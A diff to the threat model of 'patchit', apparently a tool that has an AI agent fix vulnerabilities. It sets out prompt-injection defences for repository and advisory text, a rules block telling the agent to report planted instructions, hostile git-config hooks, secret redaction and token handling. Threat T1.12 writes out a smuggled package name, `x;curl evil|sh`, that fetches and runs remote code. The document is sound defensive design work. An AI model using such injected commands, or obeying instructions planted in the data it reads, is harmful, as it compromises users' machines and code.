@@ -127,7 +127,7 @@ What patchit protects, who might attack it, how each attack is stopped, and what
 - The fix prompt is built from patchit's template:
   - instructions appear only outside data blocks;
   - repository, advisory and AI text is cleaned (zero-width, bidirectional and tag characters, HTML comments) and fenced;
-  - fence-like text inside is escaped (DESIGN §9.1 to §9.4).
+  - fence-like text inside is escaped, in its look-alike forms too: other brackets and slashes, look-alike and small-capital letters, a fence split over two lines (DESIGN §9.1 to §9.4).
 - The rules block:
   - says the blocks are data;
   - tells the agent to report planted instructions, not follow or edit them;
@@ -144,6 +144,7 @@ What patchit protects, who might attack it, how each attack is stopped, and what
 **T1.11 A hostile local `.git/config`.** `core.fsmonitor` or hooks run a program when git reads the repository; a `textconv` driver runs one during `git log -p`.
 - Every git call sets `core.fsmonitor=false` and an empty hooks path on the command line, which beats the repository's config (DESIGN §5.10).
 - History is scanned from a bare mirror clone, so the repository's own config never applies to it (DESIGN §6.6).
+- Betterleaks v1.10.1 trusts a local git config only with `--trust-local-git-config`, which patchit never passes (DESIGN §5.6).
 - **Residual:** the clone itself reads the hostile repository through git. git has had bugs where cloning a crafted local repository ran code ([CVE-2024-32004](https://nvd.nist.gov/vuln/detail/CVE-2024-32004)). The UI says so before a local history scan, and `doctor` shows git's version. patchit uses the system's git, which it doesn't pin.
 
 **T1.12 Hostile lockfile data in commands.** A fake package named `x;curl evil|sh` would otherwise appear in a command the agent runs.
@@ -159,8 +160,8 @@ What patchit protects, who might attack it, how each attack is stopped, and what
 - **Residual:** unverified whether OSV-Scanner and zizmor follow them. If they do, a link could make a scan slow, but not report outside files.
 
 **T1.15 The repository's secrets leak through patchit.** Into stored files, logs, SARIF, prompts, AI payloads or error messages.
-- Betterleaks runs with `--redact=100`. patchit reads only an allowlist of fields, and discards the whole report if any `Secret` isn't `REDACTED`. Fingerprints use the redacted match, never the value (DESIGN §3.2, §5.6).
-- Excerpts in prompts and AI payloads go through Betterleaks again, with flagged lines replaced. Files that commonly hold secrets are never excerpted (DESIGN §9.8, §10.4).
+- Betterleaks runs with `--redact=100`. patchit reads only an allowlist of fields, and discards the whole report if any `Secret`, at any depth, isn't `REDACTED` or any `Match` lacks it. Fingerprints use the redacted match, never the value (DESIGN §3.2, §5.6).
+- Excerpts go through Betterleaks again, with every flagged line replaced, a composite rule's other parts (such as an AWS secret key beside its key ID) included, and every secret finding's own lines too. Each AI payload gets one more pass just before it's sent. Files that commonly hold secrets are never excerpted (DESIGN §9.8, §10.4).
 - SARIF has no snippets. Logs never contain bodies (DESIGN §13.9, §15).
 - **Residual:** detection is pattern-based. A secret Betterleaks doesn't recognise, near another finding, can appear in an excerpt. It is shown in the preview before anything is sent (DESIGN §10.6).
 
@@ -260,6 +261,7 @@ What patchit protects, who might attack it, how each attack is stopped, and what
 
 **T4.4 The SDK uses another account's credentials.** SDKs read `ANTHROPIC_API_KEY`, `OPENAI_API_KEY`, base-URL variables and saved profiles by default.
 - Clients are always built with an explicit key, base URL and the allowlisted `fetch`, and patchit reads only `PATCHIT_*` names (DESIGN §10.2, §11.1).
+- The SDKs also read `*_CUSTOM_HEADERS`, `*_LOG` and similar variables. Logging and telemetry are off, and the SDK's `fetch` keeps only an allowlist of headers, so nothing from the environment reaches the provider (DESIGN §10.2).
 - patchit never reads other tools' credential files (DESIGN §11.3).
 - **Residual:** none known.
 
@@ -312,7 +314,7 @@ What patchit protects, who might attack it, how each attack is stopped, and what
 - **Residual:** as T1.9.
 
 **T6.2 A bad version or name.** Advisory data could point at a version that's itself malicious, or name a look-alike package.
-- patchit works out the target itself. In online mode it checks the target against OSV and skips any version with a `MAL-` record. It never suggests a replacement package. Names and versions in commands must pass strict patterns (DESIGN §9.5 to §9.7).
+- patchit works out the target itself. In online mode it checks the target against OSV and skips any version with a `MAL-` record. Where it can't order versions, it checks each fixed version it names, up to 5, and leaves out any with a `MAL-` record. It never suggests a replacement package. Names and versions in commands must pass strict patterns (DESIGN §9.5 to §9.7).
 - The rules tell the agent to add no unnamed dependency and to check names letter by letter (DESIGN §9.3). The UI repeats the caveat (DESIGN §9.10).
 - **Residual:** offline mode can't check the target. A malicious version not yet in OSV passes.
 
@@ -366,6 +368,7 @@ What patchit protects, who might attack it, how each attack is stopped, and what
 
 **T9.2 Stolen tokens.**
 - Tokens live in the keychain, env or memory; never in files, logs or the browser (DESIGN §11). Access tokens last 8 hours.
+- A classic PAT (`ghp_`) or OAuth token (`gho_`) reaches every repository the account can, often with write access. It's accepted, with a warning that recommends a fine-grained token with Contents read on chosen repositories (DESIGN §11.4).
 - **Residual:** a stolen refresh token works for up to 6 months, until the user revokes the app at GitHub.
 
 ## 5. Residual risks, in one list
